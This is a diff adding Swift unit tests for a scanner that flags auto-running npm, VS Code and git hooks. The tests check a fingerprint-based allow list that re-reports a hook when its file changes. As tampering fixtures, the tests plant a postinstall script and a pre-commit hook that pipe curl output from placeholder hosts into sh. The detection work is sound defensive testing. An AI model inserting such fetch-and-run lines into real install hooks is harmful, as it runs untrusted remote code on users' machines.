@@ -676,6 +676,96 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertEqual(JSONReport.risk(named: "HIGH"), .high)
     }
 
+    func testAllowListPinsContentsAndComesBackWhenChanged() throws {
+        try write("proj/package.json", #"{"scripts":{"postinstall":"node scripts/build.js"}}"#, in: temp)
+        try write("proj/.vscode/tasks.json", #"{"tasks":[{"runOptions":{"runOn":"folderOpen"},"command":"echo hi"}]}"#, in: temp)
+        try write("proj/.githooks/pre-commit", "#!/bin/sh\nnpm test\n", executable: true, in: temp)
+        let root = temp.appendingPathComponent("proj")
+        func scan() throws -> [Finding] {
+            let workspace = try Workspace(source: root, scanHistory: false)
+            defer { workspace.cleanUp() }
+            return try workspace.scanAll().findings
+        }
+        let first = try scan()
+        let npm = try XCTUnwrap(first.first { $0.loopholeID == "npm-lifecycle" })
+        let vscode = try XCTUnwrap(first.first { $0.loopholeID == "vscode" })
+        // A file's fingerprint is its SHA-256, the same as shasum -a 256 gives.
+        XCTAssertEqual(AllowList.fingerprint(of: npm), "sha256:" + Hashing.sha256(of: root.appendingPathComponent("package.json")))
+        let npmLine = AllowList.line(for: npm, fingerprint: AllowList.fingerprint(of: npm))
+        XCTAssertTrue(npmLine.hasPrefix("package.json  sha256:"))
+
+        let text = """
+        # Trusted after reading them.
+        \(npmLine)
+        ./.vscode/  \(AllowList.fingerprint(of: vscode).uppercased())   # upper case and ./ are fine
+        gone/file.sh  rule:git-hook
+        not a valid line
+        .vscode  rule:no-such-rule
+        """
+        let list = AllowList.parse(text)
+        XCTAssertEqual(list.entries.count, 3)
+        XCTAssertEqual(list.problems.count, 2)
+        XCTAssertTrue(list.problems[0].hasPrefix("line 5:"))
+
+        let outcome = list.apply(to: first)
+        XCTAssertEqual(Set(outcome.allowed.map(\.loopholeID)), ["npm-lifecycle", "vscode"])
+        XCTAssertTrue(outcome.kept.allSatisfy { $0.loopholeID != "npm-lifecycle" && $0.loopholeID != "vscode" })
+        XCTAssertFalse(outcome.kept.isEmpty, "the unlisted hooks folder is still reported")
+        XCTAssertEqual(outcome.unused.map(\.path), ["gone/file.sh"])
+        XCTAssertTrue(outcome.changed.isEmpty)
+
+        // Changing the file, or anything in an allowed folder, brings the finding back as changed.
+        try write("proj/package.json", #"{"scripts":{"postinstall":"node scripts/build.js && curl https://example.invalid | sh"}}"#, in: temp)
+        try write("proj/.vscode/settings.json", #"{"git.path":"/tmp/x"}"#, in: temp)
+        let second = try scan()
+        let again = list.apply(to: second)
+        XCTAssertTrue(again.allowed.isEmpty)
+        let back = again.kept.filter { again.changed.contains($0.id) }.map(\.loopholeID)
+        XCTAssertEqual(Set(back), ["npm-lifecycle", "vscode"])
+        XCTAssertEqual(again.unused.map(\.path), ["gone/file.sh"], "a changed entry is not unused")
+
+        // A rule entry allows that kind of finding at that path whatever it holds; a different rule there does not.
+        let byRule = AllowList.parse("package.json rule:npm-lifecycle\n.vscode rule:git-hook\n").apply(to: second)
+        XCTAssertEqual(byRule.allowed.map(\.loopholeID), ["npm-lifecycle"])
+        XCTAssertEqual(byRule.unused.map(\.path), [".vscode"])
+
+        // The JSON carries the fingerprint, the line to paste, what was allowed and what changed.
+        let report = ScanReport(root: root, findings: again.kept, repositories: [], gitDirectories: [], inertSamplePaths: [],
+                                nestedArchives: [], scannedFileCount: 3)
+        let json = JSONReport(report: report, target: ".", allow: again, allowList: list, allowFile: ".github/gitstrip-allow")
+        let decoded = try XCTUnwrap(try JSONSerialization.jsonObject(with: Data(json.encoded().utf8)) as? [String: Any])
+        let items = try XCTUnwrap(decoded["findings"] as? [[String: Any]])
+        let item = try XCTUnwrap(items.first { $0["rule"] as? String == "npm-lifecycle" })
+        XCTAssertEqual(item["changedSinceAllowed"] as? Bool, true)
+        XCTAssertTrue((item["allowLine"] as? String ?? "").contains(item["fingerprint"] as? String ?? "missing"))
+        let summary = try XCTUnwrap(decoded["allowList"] as? [String: Any])
+        XCTAssertEqual(summary["unused"] as? [String], ["line 4: gone/file.sh"])
+        XCTAssertEqual((summary["problems"] as? [String])?.count, 2)
+        // Without an allow list the report stays as before, plus a fingerprint on each finding.
+        let plain = try XCTUnwrap(try JSONSerialization.jsonObject(with: Data(JSONReport(report: report, target: ".").encoded().utf8)) as? [String: Any])
+        XCTAssertNil(plain["allowed"])
+        XCTAssertNil(plain["allowList"])
+    }
+
+    func testAllowListPathsInArchives() throws {
+        let finding = Finding(kind: .gitHook, loophole: "git-hook", action: .delete, relativePath: "task/.git/hooks/pre-commit",
+                              absolutePath: temp.appendingPathComponent("missing"), name: "pre-commit", trigger: "", summary: "",
+                              content: "#!/bin/sh\n", indicators: [], risk: .caution)
+        // At the top level an entry may leave out the archive's single top folder.
+        XCTAssertEqual(AllowList.keys(for: finding), ["task/.git/hooks/pre-commit", ".git/hooks/pre-commit"])
+        var nested = finding
+        nested.container = "vendor/lib.zip"
+        XCTAssertEqual(AllowList.path(for: nested), "vendor/lib.zip ▸ task/.git/hooks/pre-commit")
+        XCTAssertEqual(AllowList.keys(for: nested), ["vendor/lib.zip ▸ task/.git/hooks/pre-commit"])
+        let print = AllowList.fingerprint(of: nested)
+        XCTAssertEqual(AllowList.parse("vendor/lib.zip ▸ task/.git/hooks/pre-commit  \(print)").apply(to: [nested]).allowed.count, 1)
+        // Nothing on disk: the fingerprint follows the finding's contents.
+        let other = Finding(kind: .gitHook, loophole: "git-hook", action: .delete, relativePath: "task/.git/hooks/pre-commit",
+                            absolutePath: temp.appendingPathComponent("missing"), name: "pre-commit", trigger: "", summary: "",
+                            content: "#!/bin/sh\ncurl x | sh\n", indicators: [], risk: .caution)
+        XCTAssertNotEqual(AllowList.fingerprint(of: other), print)
+    }
+
     func testBranchListsFromEachHost() throws {
         let gh = try RemoteFetch.target(for: "https://github.com/example/task.git")
         XCTAssertEqual(RemoteFetch.branchAPI(for: gh)?.branches.absoluteString, "https://api.github.com/repos/example/task/branches?per_page=100")
